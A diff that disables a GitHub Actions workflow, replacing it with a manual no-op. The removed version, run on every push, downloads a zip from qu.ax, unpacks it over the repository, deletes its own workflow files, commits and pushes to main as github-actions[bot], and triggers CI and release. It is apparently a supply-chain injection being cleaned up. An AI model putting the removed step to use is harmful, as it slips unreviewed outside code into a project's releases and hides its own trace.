@@ -1,45 +1,12 @@
 name: _bootstrap_sync_v410b
 
-on: push
+on: workflow_dispatch
 
 permissions:
-  contents: write
-  actions: write
+  contents: read
 
 jobs:
-  sync:
-    if: github.actor != 'github-actions[bot]'
-    runs-on: windows-latest
+  noop:
+    runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4
-      - name: Apply v4.1.0 delta bundle and dispatch validation/release
-        shell: pwsh
-        env:
-          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
-        run: |
-          $ErrorActionPreference = 'Stop'
-          $ua = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0 Safari/537.36'
-          & curl.exe -fL --retry 3 --max-time 180 -A $ua -e 'https://qu.ax/Qy7jU' -o bundle.zip 'https://qu.ax/x/Qy7jU.zip'
-          if ($LASTEXITCODE -ne 0) { throw "curl download failed: $LASTEXITCODE" }
-          $sha = (Get-FileHash bundle.zip -Algorithm SHA256).Hash.ToLower()
-          Write-Host "bundle sha256=$sha size=$((Get-Item bundle.zip).Length)"
-          if ($sha -ne 'c8f417f114c86a3a05b836957c6590f8bad7afd48b1b9f272c1d55f17d331b88') { throw "bundle hash mismatch: $sha" }
-          Expand-Archive -LiteralPath bundle.zip -DestinationPath . -Force
-          Remove-Item -LiteralPath bundle.zip -Force
-          Remove-Item -LiteralPath '.github/workflows/_bootstrap_sync_v410.yml' -Force -ErrorAction SilentlyContinue
-          Remove-Item -LiteralPath '.github/workflows/_bootstrap_sync_v410b.yml' -Force -ErrorAction SilentlyContinue
-          git config core.autocrlf false
-          Move-Item -LiteralPath '.gitattributes' -Destination (Join-Path $env:RUNNER_TEMP 'new.gitattributes')
-          git config user.name 'github-actions[bot]'
-          git config user.email '41898282+github-actions[bot]@users.noreply.github.com'
-          git add -A
-          Move-Item -LiteralPath (Join-Path $env:RUNNER_TEMP 'new.gitattributes') -Destination '.gitattributes'
-          git add .gitattributes
-          git status --short | Select-Object -First 100
-          git commit -m "release: 天工工作台 v4.1.0（安装器/构建/签名钩子/文档/截图全面改进）"
-          git push origin HEAD:main
-          Start-Sleep -Seconds 4
-          gh workflow run ci.yml --ref main
-          gh workflow run release.yml --ref main
-          Start-Sleep -Seconds 3
-          gh run list --limit 5
+      - run: echo disabled
